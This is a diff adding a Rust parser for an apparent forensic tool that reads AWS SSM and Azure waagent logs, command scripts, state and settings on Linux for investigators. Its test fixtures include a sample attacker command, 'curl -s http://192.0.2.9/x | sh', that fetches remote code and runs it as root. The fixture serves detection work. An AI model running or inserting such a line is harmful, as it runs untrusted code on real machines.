@@ -1,0 +1,713 @@
+//! `cloud_agents`: what the cloud's own agents on a Linux machine were told
+//! to do, and what they wrote while doing it. AWS's Systems Manager agent
+//! (SSM) and Azure's Linux agent (`waagent`) each run commands sent from
+//! the cloud's console or API (Run Command), as root, with no sign-in on
+//! the machine: someone holding the cloud account can use them as a way
+//! in, and they leave their scripts and output behind.
+//!
+//! What is read, and the row each gives (`record`):
+//!
+//! - `log`: each line of the agents' logs (`/var/log/amazon/ssm`,
+//!   `/var/log/waagent.log`, `/var/log/azure`), rotated and compressed
+//!   ones included.
+//! - `command`: each folder a command was run from, with the script the
+//!   agent wrote and what it printed: SSM's
+//!   `<instance>/document/orchestration/<command>/<plugin>/<step>/`
+//!   (`_script.sh`, `stdout`, `stderr`), and the Azure handlers'
+//!   `/var/lib/waagent/<handler>/download/[<name>/]<seq>/` (`script.sh`,
+//!   `stdout`, `stderr`, and the files a Custom Script was given).
+//! - `state`: SSM's record of each document it ran
+//!   (`document/state/{pending,current,completed}/<command>`): its name,
+//!   status, who it ran as, and each step with the commands given and
+//!   their result.
+//! - `session`: the files a Session Manager session left
+//!   (`session/orchestration/<session>/...`), a transcript among them.
+//! - `registration`: SSM's record of a machine registered by hand to an
+//!   AWS account (`Vault/Store/RegistrationKey`, `registration`): the
+//!   managed instance id and region. Its private key is not given; the
+//!   file travels in the package when the profile collects it.
+//! - `settings`: the agents' settings (`/etc/amazon/ssm`,
+//!   `/etc/waagent.conf`) and each Azure handler's settings for a run
+//!   (`config/<seq>.settings`); its protected settings are given as
+//!   stored, encrypted to the machine's certificate.
+//! - `status`: each Azure handler's report of a run (`status/<seq>.status`).
+//!
+//! Columns:
+//!   agent               `aws_ssm` or `azure`
+//!   record              as above
+//!   line                a log line's number in its file
+//!   timestamp           UTC epoch ms, where the time written carries its
+//!                       zone (waagent's, Azure handlers', SSM's state)
+//!   time_written        the time as written; SSM's logs carry no zone and
+//!                       are the machine's local time
+//!   level, component, message   of a log line or a status
+//!   id                  the command, session or sequence number
+//!   step                SSM's plugin and step folder; the Azure handler's
+//!                       folder; the state folder (`completed` ...)
+//!   document_name, status, run_as   of an SSM document or Azure status
+//!   script, stdout, stderr      a command folder's files, as text
+//!   files               the names of every file in a command folder
+//!   steps               SSM's steps of a document: name, status, code,
+//!                       times, commands, output
+//!   content             a file read whole: JSON as an object, else text;
+//!                       a command folder's other files by name
+//!   text                a log line as written
+//!   error               what could not be read
+
+use std::collections::BTreeMap;
+use std::io::{BufRead, BufReader};
+
+use forensickle_core::Platform;
+use serde_json::{json, Map, Value};
+
+use crate::mac_startup::{begin, text_of};
+use crate::{ParseError, Parser, SourceFile};
+
+const FIELDS: &[&str] = &[
+    "path",
+    "name",
+    "username",
+    "user_sid",
+    "file_created",
+    "file_modified",
+    "file_accessed",
+    "file_changed",
+    "file_size",
+    "agent",
+    "record",
+    "line",
+    "timestamp",
+    "time_written",
+    "level",
+    "component",
+    "message",
+    "id",
+    "step",
+    "document_name",
+    "status",
+    "run_as",
+    "script",
+    "stdout",
+    "stderr",
+    "files",
+    "steps",
+    "content",
+    "text",
+    "error",
+];
+
+/// Files of a command folder read as text into `content`, up to this size.
+const OTHER_FILE_LIMIT: usize = 1 << 20;
+
+fn agent_of(path: &str) -> &'static str {
+    if path.contains("amazon") {
+        "aws_ssm"
+    } else {
+        "azure"
+    }
+}
+
+fn put(entry: &mut Map<String, Value>, key: &str, value: Value) {
+    entry.insert(key.into(), value);
+}
+
+fn file_name(path: &str) -> &str {
+    path.rsplit('/').next().unwrap_or(path)
+}
+
+fn folder(path: &str) -> &str {
+    path.rsplit_once('/').map_or("", |(dir, _)| dir)
+}
+
+fn is_log(path: &str) -> bool {
+    path.starts_with("/var/log/")
+}
+
+fn is_command_file(path: &str) -> bool {
+    path.contains("/document/orchestration/")
+        || (path.starts_with("/var/lib/waagent/") && path.contains("/download/"))
+}
+
+/// A time as written, given in UTC where it carries its zone.
+fn when(entry: &mut Map<String, Value>, written: &str) {
+    put(entry, "time_written", json!(written));
+    let shaped = written.replacen('/', "-", 2);
+    put(
+        entry,
+        "timestamp",
+        json!(crate::ai_tools::written_time(&shaped)),
+    );
+}
+
+fn json_or_text(source: &SourceFile) -> Result<Value, ParseError> {
+    let text = text_of(source)?;
+    Ok(serde_json::from_str::<Value>(&text).unwrap_or(Value::String(text)))
+}
+
+/// A log line: `time=... rest` (Azure's handlers), `2026-12-23
+/// 10:00:00.0001 LEVEL [component] message` (SSM), or
+/// `2026-12-23T10:00:00.000000Z LEVEL Process Thread message` (waagent).
+/// A line with no time at its start (a continued message) is all message.
+fn log_line(entry: &mut Map<String, Value>, text: &str, waagent: bool) {
+    if let Some(rest) = text.strip_prefix("time=") {
+        let (time, rest) = rest.split_once(' ').unwrap_or((rest, ""));
+        when(entry, time.trim_matches('"'));
+        if let Some(level) = rest.split(' ').find_map(|pair| pair.strip_prefix("level=")) {
+            put(entry, "level", json!(level.trim_matches('"')));
+        }
+        put(entry, "message", json!(rest));
+        return;
+    }
+    let bytes = text.as_bytes();
+    let dated = bytes.len() >= 19
+        && bytes[..4].iter().all(u8::is_ascii_digit)
+        && matches!(bytes[4], b'-' | b'/')
+        && bytes[7] == bytes[4];
+    if !dated {
+        put(entry, "message", json!(text));
+        return;
+    }
+    let mut words = text.splitn(2, ' ');
+    let first = words.next().unwrap_or("");
+    let mut rest = words.next().unwrap_or("");
+    let time = if bytes[10] == b'T' {
+        first.to_string()
+    } else {
+        let (clock, after) = rest.split_once(' ').unwrap_or((rest, ""));
+        rest = after;
+        format!("{first} {clock}")
+    };
+    when(entry, &time);
+    let (word, after) = rest.split_once(' ').unwrap_or((rest, ""));
+    if !word.is_empty() && word.chars().all(|c| c.is_ascii_uppercase()) {
+        put(entry, "level", json!(word));
+        rest = after;
+    }
+    if waagent {
+        let mut parts = rest.splitn(3, ' ');
+        let (process, thread) = (parts.next().unwrap_or(""), parts.next().unwrap_or(""));
+        put(
+            entry,
+            "component",
+            json!(format!("{process} {thread}").trim()),
+        );
+        rest = parts.next().unwrap_or("");
+    } else {
+        let mut component = String::new();
+        while let Some(inner) = rest.strip_prefix('[') {
+            let Some(close) = inner.find(']') else {
+                break;
+            };
+            if !component.is_empty() {
+                component.push(' ');
+            }
+            component.push_str(&rest[..close + 2]);
+            rest = inner[close + 1..].trim_start();
+        }
+        if !component.is_empty() {
+            put(entry, "component", json!(component));
+        }
+    }
+    put(entry, "message", json!(rest));
+}
+
+/// One row for each folder a command ran in.
+fn command(sources: &[&SourceFile]) -> Map<String, Value> {
+    const SCRIPTS: [&str; 3] = ["_script.sh", "script.sh", "_script.ps1"];
+    let primary = sources
+        .iter()
+        .find(|s| SCRIPTS.contains(&file_name(&s.original_path)))
+        .or_else(|| {
+            sources
+                .iter()
+                .find(|s| file_name(&s.original_path) == "stdout")
+        })
+        .unwrap_or(&sources[0]);
+    let path = &primary.original_path;
+    let mut entry = begin(primary, FIELDS);
+    let agent = agent_of(path);
+    put(&mut entry, "agent", json!(agent));
+    put(&mut entry, "record", json!("command"));
+    let dir = folder(path);
+    if let Some((_, after)) = dir.split_once("/document/orchestration/") {
+        let (id, step) = after.split_once('/').unwrap_or((after, ""));
+        put(&mut entry, "id", json!(id));
+        put(
+            &mut entry,
+            "step",
+            json!((!step.is_empty()).then_some(step)),
+        );
+    } else if let Some((before, after)) = dir.split_once("/download/") {
+        put(&mut entry, "id", json!(after));
+        put(&mut entry, "step", json!(file_name(before)));
+    }
+    let mut errors = Vec::new();
+    let mut others = Map::new();
+    let mut names = Vec::new();
+    for source in sources {
+        let name = file_name(&source.original_path);
+        names.push(name.to_string());
+        let key = match name {
+            "stdout" | "stderr" => name,
+            _ if SCRIPTS.contains(&name) => "script",
+            _ => "",
+        };
+        let read = || -> Result<Option<String>, ParseError> {
+            let bytes = crate::lnk::bytes_of(source)?;
+            if key.is_empty() && bytes.len() > OTHER_FILE_LIMIT {
+                return Ok(None);
+            }
+            Ok(Some(String::from_utf8_lossy(&bytes).into_owned()))
+        };
+        match read() {
+            Ok(Some(text)) if key.is_empty() => {
+                others.insert(name.to_string(), json!(text));
+            }
+            Ok(Some(text)) => put(&mut entry, key, json!(text)),
+            Ok(None) => {}
+            Err(why) => errors.push(format!("{name}: {why}")),
+        }
+    }
+    put(&mut entry, "files", json!(names));
+    if !others.is_empty() {
+        put(&mut entry, "content", Value::Object(others));
+    }
+    if !errors.is_empty() {
+        put(&mut entry, "error", json!(errors.join("; ")));
+    }
+    entry
+}
+
+fn text_at<'a>(value: &'a Value, keys: &[&str]) -> Option<&'a str> {
+    let mut at = value;
+    for key in keys {
+        at = at.get(key)?;
+    }
+    at.as_str().filter(|text| !text.is_empty())
+}
+
+/// SSM's record of a document it ran.
+fn state(entry: &mut Map<String, Value>, value: &Value) {
+    let info = &value["DocumentInformation"];
+    let id = text_at(info, &["CommandID"])
+        .or_else(|| text_at(info, &["DocumentID"]))
+        .or_else(|| text_at(info, &["AssociationID"]));
+    put(entry, "id", json!(id));
+    put(
+        entry,
+        "document_name",
+        json!(text_at(info, &["DocumentName"])),
+    );
+    put(entry, "status", json!(text_at(info, &["DocumentStatus"])));
+    let run_as = text_at(info, &["RunAsUser"]).or_else(|| text_at(info, &["SessionOwner"]));
+    put(entry, "run_as", json!(run_as));
+    if let Some(created) = text_at(info, &["CreatedDate"]) {
+        when(entry, created);
+    }
+    let steps: Vec<Value> = value["InstancePluginsInformation"]
+        .as_array()
+        .map(|plugins| {
+            plugins
+                .iter()
+                .map(|plugin| {
+                    let result = &plugin["Result"];
+                    let properties = &plugin["Configuration"]["Properties"];
+                    let commands = match properties {
+                        Value::Array(items) => {
+                            Value::Array(items.iter().map(|i| i["runCommand"].clone()).collect())
+                        }
+                        other => other.get("runCommand").cloned().unwrap_or(Value::Null),
+                    };
+                    json!({
+                        "name": plugin["Name"],
+                        "id": plugin["Id"],
+                        "status": result["status"],
+                        "code": result["code"],
+                        "start": result["startDateTime"],
+                        "end": result["endDateTime"],
+                        "commands": commands,
+                        "output": result["output"],
+                        "stdout": result["standardOutput"],
+                        "stderr": result["standardError"],
+                        "error": result["error"],
+                    })
+                })
+                .collect()
+        })
+        .unwrap_or_default();
+    put(entry, "steps", json!(steps));
+}
+
+/// An Azure handler's report of a run: `[{"status": {...},
+/// "timestampUTC": ...}]`.
+fn azure_status(entry: &mut Map<String, Value>, value: &Value) {
+    let first = value.get(0).unwrap_or(value);
+    if let Some(time) = text_at(first, &["timestampUTC"]) {
+        when(entry, time);
+    }
+    let status = &first["status"];
+    put(entry, "status", json!(text_at(status, &["status"])));
+    put(entry, "component", json!(text_at(status, &["operation"])));
+    put(
+        entry,
+        "message",
+        json!(text_at(status, &["formattedMessage", "message"])),
+    );
+}
+
+/// The private key in SSM's registration is left out.
+fn without_private_key(value: &mut Value) {
+    if let Value::Object(map) = value {
+        map.retain(|key, _| !key.eq_ignore_ascii_case("privatekey"));
+    }
+}
+
+fn one_file(source: &SourceFile) -> (&'static str, Map<String, Value>) {
+    let path = source.original_path.as_str();
+    let mut entry = begin(source, FIELDS);
+    put(&mut entry, "agent", json!(agent_of(path)));
+    let name = file_name(path);
+    let record = if path.contains("/session/orchestration/") {
+        "session"
+    } else if path.contains("/document/state/") {
+        "state"
+    } else if path.contains("/Vault/Store/") || path.ends_with("/amazon/ssm/registration") {
+        "registration"
+    } else if name.ends_with(".status") {
+        "status"
+    } else {
+        "settings"
+    };
+    put(&mut entry, "record", json!(record));
+    let mut content = match json_or_text(source) {
+        Ok(content) => content,
+        Err(why) => {
+            put(&mut entry, "error", json!(why.to_string()));
+            return (record, entry);
+        }
+    };
+    match record {
+        "session" => {
+            if let Some((_, after)) = path.split_once("/session/orchestration/") {
+                let (id, step) = after.split_once('/').unwrap_or((after, ""));
+                put(&mut entry, "id", json!(id));
+                put(&mut entry, "step", json!(folder(step)));
+            }
+        }
+        "state" => {
+            let dir = folder(path);
+            put(&mut entry, "step", json!(file_name(dir)));
+            if content.is_object() {
+                state(&mut entry, &content);
+            } else {
+                put(&mut entry, "error", json!("the state is not JSON"));
+            }
+        }
+        "registration" => {
+            without_private_key(&mut content);
+            let id = text_at(&content, &["instanceID"]).map(str::to_string);
+            put(&mut entry, "id", json!(id));
+            put(&mut entry, "step", json!(name));
+        }
+        "status" => {
+            put(&mut entry, "id", json!(name.trim_end_matches(".status")));
+            put(&mut entry, "step", json!(file_name(folder(folder(path)))));
+            azure_status(&mut entry, &content);
+        }
+        _ => {
+            if let Some(seq) = name.strip_suffix(".settings") {
+                put(&mut entry, "id", json!(seq));
+                put(&mut entry, "step", json!(file_name(folder(folder(path)))));
+            }
+        }
+    }
+    put(&mut entry, "content", content);
+    (record, entry)
+}
+
+pub struct CloudAgents;
+
+impl Parser for CloudAgents {
+    fn artifact_id(&self) -> &'static str {
+        "cloud_agents"
+    }
+
+    fn platforms(&self) -> &'static [Platform] {
+        &[Platform::Linux]
+    }
+
+    fn fields(&self) -> &'static [&'static str] {
+        FIELDS
+    }
+
+    fn streamed(&self) -> bool {
+        true
+    }
+
+    /// A command's script and output are separate files, given as one row.
+    fn together(&self) -> bool {
+        true
+    }
+
+    fn parse(&self, sources: &[SourceFile]) -> Result<Vec<Value>, ParseError> {
+        let mut entries = Vec::new();
+        self.parse_each(sources, &mut |entry| {
+            entries.push(entry);
+            Ok(())
+        })?;
+        Ok(entries)
+    }
+
+    fn parse_each(
+        &self,
+        sources: &[SourceFile],
+        sink: &mut dyn FnMut(Value) -> Result<(), ParseError>,
+    ) -> Result<Value, ParseError> {
+        let mut folders: BTreeMap<&str, Vec<&SourceFile>> = BTreeMap::new();
+        let mut counts: BTreeMap<&str, u64> = BTreeMap::new();
+        for source in sources {
+            let path = source.original_path.as_str();
+            if is_log(path) {
+                continue;
+            }
+            if is_command_file(path) {
+                folders.entry(folder(path)).or_default().push(source);
+                continue;
+            }
+            let (record, entry) = one_file(source);
+            *counts.entry(record).or_default() += 1;
+            sink(Value::Object(entry))?;
+        }
+        for files in folders.values() {
+            *counts.entry("command").or_default() += 1;
+            sink(Value::Object(command(files)))?;
+        }
+        for source in sources.iter().filter(|s| is_log(&s.original_path)) {
+            let path = &source.original_path;
+            let agent = agent_of(path);
+            let waagent = file_name(path).starts_with("waagent.log");
+            let failed = |why: String| {
+                let mut entry = begin(source, FIELDS);
+                put(&mut entry, "agent", json!(agent));
+                put(&mut entry, "record", json!("log"));
+                put(&mut entry, "error", json!(why));
+                entry
+            };
+            let opened = match source.open() {
+                Ok(opened) => opened,
+                Err(why) => {
+                    sink(Value::Object(failed(why.to_string())))?;
+                    continue;
+                }
+            };
+            let mut reader = BufReader::new(opened);
+            let gzip = reader
+                .fill_buf()
+                .map(|head| head.starts_with(&[0x1f, 0x8b]))
+                .unwrap_or(false);
+            let mut reader: Box<dyn BufRead> = if gzip {
+                Box::new(BufReader::new(flate2::read::MultiGzDecoder::new(reader)))
+            } else {
+                Box::new(reader)
+            };
+            let mut raw = Vec::new();
+            let mut number = 0u64;
+            loop {
+                raw.clear();
+                match reader.read_until(b'\n', &mut raw) {
+                    Ok(0) => break,
+                    Ok(_) => {}
+                    Err(why) => {
+                        sink(Value::Object(failed(why.to_string())))?;
+                        break;
+                    }
+                }
+                number += 1;
+                let text = String::from_utf8_lossy(&raw);
+                let text = text.trim_end_matches(['\n', '\r']);
+                if text.trim().is_empty() {
+                    continue;
+                }
+                *counts.entry("log").or_default() += 1;
+                let mut entry = begin(source, FIELDS);
+                put(&mut entry, "agent", json!(agent));
+                put(&mut entry, "record", json!("log"));
+                put(&mut entry, "line", json!(number));
+                put(&mut entry, "text", json!(text));
+                log_line(&mut entry, text, waagent);
+                sink(Value::Object(entry))?;
+            }
+        }
+        Ok(json!(counts))
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn source(path: &str, text: &str) -> SourceFile {
+        SourceFile::from_bytes(path, text.as_bytes().to_vec())
+    }
+
+    fn read(sources: &[SourceFile]) -> Vec<Value> {
+        let entries = CloudAgents.parse(sources).unwrap();
+        crate::assert_declared_fields("cloud_agents", FIELDS, &entries);
+        entries
+    }
+
+    const SSM: &str = "/var/lib/amazon/ssm/i-0lab/document";
+
+    #[test]
+    fn ssm_commands_state_registration_and_logs() {
+        let run = format!("{SSM}/orchestration/0b1c-lab/awsrunShellScript/0.awsrunShellScript");
+        let entries = read(&[
+            source(&format!("{run}/_script.sh"), "id\ncurl -s http://192.0.2.9/x | sh\n"),
+            source(&format!("{run}/stdout"), "uid=0(root) gid=0(root)\n"),
+            source(&format!("{run}/stderr"), ""),
+            source(
+                &format!("{SSM}/state/completed/0b1c-lab"),
+                r#"{"DocumentInformation":{"CommandID":"0b1c-lab","DocumentName":"AWS-RunShellScript","DocumentStatus":"Success","CreatedDate":"2026-12-23T15:00:00.000Z","RunAsUser":""},
+                    "InstancePluginsInformation":[{"Name":"aws:runShellScript","Id":"0.aws:runShellScript",
+                    "Configuration":{"Properties":{"id":"0.aws:runShellScript","runCommand":["id","curl -s http://192.0.2.9/x | sh"]}},
+                    "Result":{"status":"Success","code":0,"output":"uid=0(root)","startDateTime":"2026-12-23T15:00:01Z"}}]}"#,
+            ),
+            source(
+                "/var/lib/amazon/ssm/Vault/Store/RegistrationKey",
+                r#"{"instanceID":"mi-0lab","region":"us-east-1","privateKey":"MADE-UP-KEY","privateKeyType":"Rsa"}"#,
+            ),
+            source(
+                "/var/lib/amazon/ssm/i-0lab/session/orchestration/ada-0lab/Standard_Stream/ipcTempFile.log",
+                "$ whoami\nssm-user\n",
+            ),
+            source(
+                "/var/log/amazon/ssm/amazon-ssm-agent.log",
+                "2026-12-23 10:00:00.0074 INFO [ssm-agent-worker] [MessageService] Sending reply\n\
+2026-12-23 10:00:01 ERROR [NewEC2Identity @ ec2_identity.go.337] [EC2Identity] Failed\n\
+  a continued line\n",
+            ),
+        ]);
+        let command = entries.iter().find(|e| e["record"] == "command").unwrap();
+        assert_eq!(command["agent"], "aws_ssm");
+        assert_eq!(command["id"], "0b1c-lab");
+        assert_eq!(command["step"], "awsrunShellScript/0.awsrunShellScript");
+        assert_eq!(command["name"], "_script.sh");
+        assert!(command["script"].as_str().unwrap().contains("192.0.2.9"));
+        assert_eq!(command["stdout"], "uid=0(root) gid=0(root)\n");
+        assert_eq!(command["stderr"], "");
+        assert_eq!(command["files"].as_array().unwrap().len(), 3);
+        let state = entries.iter().find(|e| e["record"] == "state").unwrap();
+        assert_eq!(state["id"], "0b1c-lab");
+        assert_eq!(state["step"], "completed");
+        assert_eq!(state["document_name"], "AWS-RunShellScript");
+        assert_eq!(state["status"], "Success");
+        assert_eq!(state["run_as"], Value::Null);
+        assert_eq!(state["timestamp"], 1798038000000i64);
+        assert_eq!(
+            state["steps"][0]["commands"][1],
+            "curl -s http://192.0.2.9/x | sh"
+        );
+        assert_eq!(state["steps"][0]["code"], 0);
+        let registration = entries
+            .iter()
+            .find(|e| e["record"] == "registration")
+            .unwrap();
+        assert_eq!(registration["id"], "mi-0lab");
+        assert_eq!(registration["content"]["region"], "us-east-1");
+        assert!(registration["content"].get("privateKey").is_none());
+        assert_eq!(registration["content"]["privateKeyType"], "Rsa");
+        let session = entries.iter().find(|e| e["record"] == "session").unwrap();
+        assert_eq!(session["id"], "ada-0lab");
+        assert_eq!(session["step"], "Standard_Stream");
+        assert_eq!(session["content"], "$ whoami\nssm-user\n");
+        let logs: Vec<&Value> = entries.iter().filter(|e| e["record"] == "log").collect();
+        assert_eq!(logs.len(), 3);
+        assert_eq!(logs[0]["time_written"], "2026-12-23 10:00:00.0074");
+        assert_eq!(logs[0]["timestamp"], Value::Null);
+        assert_eq!(logs[0]["level"], "INFO");
+        assert_eq!(logs[0]["component"], "[ssm-agent-worker] [MessageService]");
+        assert_eq!(logs[0]["message"], "Sending reply");
+        assert_eq!(logs[1]["level"], "ERROR");
+        assert_eq!(logs[1]["message"], "Failed");
+        assert_eq!(logs[2]["message"], "a continued line");
+        assert_eq!(logs[2]["line"], 3);
+    }
+
+    #[test]
+    fn azure_runs_settings_status_and_logs() {
+        let entries = read(&[
+            source(
+                "/var/lib/waagent/run-command-handler/download/labRun/0/script.sh",
+                "#!/bin/sh\nid\n",
+            ),
+            source(
+                "/var/lib/waagent/run-command-handler/download/labRun/0/stdout",
+                "uid=0(root)\n",
+            ),
+            source("/var/lib/waagent/custom-script/download/1/tool.py", "print('x')\n"),
+            source("/var/lib/waagent/custom-script/download/1/stdout", "x\n"),
+            source(
+                "/var/lib/waagent/Microsoft.CPlat.Core.RunCommandHandlerLinux-1.3.2/config/0.settings",
+                r#"{"runtimeSettings":[{"handlerSettings":{"publicSettings":{"source":{"script":"id"}},"protectedSettings":"MIIB-made-up"}}]}"#,
+            ),
+            source(
+                "/var/lib/waagent/Microsoft.CPlat.Core.RunCommandHandlerLinux-1.3.2/status/0.status",
+                r#"[{"version":"1.0","timestampUTC":"2026-12-23T15:00:02Z","status":{"operation":"Enable","status":"success","formattedMessage":{"lang":"en","message":"Execution completed"}}}]"#,
+            ),
+            source(
+                "/var/log/waagent.log",
+                "2026-12-23T15:00:00.123456Z INFO ExtHandler ExtHandler Processing extension\n",
+            ),
+            source(
+                "/var/log/azure/run-command-handler/handler.log",
+                "time=2026-12-23T15:00:01Z version=1.3.2 operation=enable seq=0 event=start\n",
+            ),
+        ]);
+        let commands: Vec<&Value> = entries
+            .iter()
+            .filter(|e| e["record"] == "command")
+            .collect();
+        assert_eq!(commands.len(), 2);
+        let custom = commands
+            .iter()
+            .find(|e| e["step"] == "custom-script")
+            .unwrap();
+        assert_eq!(custom["id"], "1");
+        assert_eq!(custom["agent"], "azure");
+        assert_eq!(custom["name"], "stdout");
+        assert_eq!(custom["content"]["tool.py"], "print('x')\n");
+        let run = commands
+            .iter()
+            .find(|e| e["step"] == "run-command-handler")
+            .unwrap();
+        assert_eq!(run["id"], "labRun/0");
+        assert_eq!(run["script"], "#!/bin/sh\nid\n");
+        assert_eq!(run["stdout"], "uid=0(root)\n");
+        let settings = entries.iter().find(|e| e["record"] == "settings").unwrap();
+        assert_eq!(settings["id"], "0");
+        assert_eq!(
+            settings["step"],
+            "Microsoft.CPlat.Core.RunCommandHandlerLinux-1.3.2"
+        );
+        assert_eq!(
+            settings["content"]["runtimeSettings"][0]["handlerSettings"]["publicSettings"]
+                ["source"]["script"],
+            "id"
+        );
+        let status = entries.iter().find(|e| e["record"] == "status").unwrap();
+        assert_eq!(status["status"], "success");
+        assert_eq!(status["component"], "Enable");
+        assert_eq!(status["message"], "Execution completed");
+        assert_eq!(status["timestamp"], 1798038002000i64);
+        let logs: Vec<&Value> = entries.iter().filter(|e| e["record"] == "log").collect();
+        assert_eq!(logs[0]["timestamp"], 1798038000123i64);
+        assert_eq!(logs[0]["level"], "INFO");
+        assert_eq!(logs[0]["component"], "ExtHandler ExtHandler");
+        assert_eq!(logs[0]["message"], "Processing extension");
+        assert_eq!(logs[1]["timestamp"], 1798038001000i64);
+        assert_eq!(
+            logs[1]["message"],
+            "version=1.3.2 operation=enable seq=0 event=start"
+        );
+    }
+}
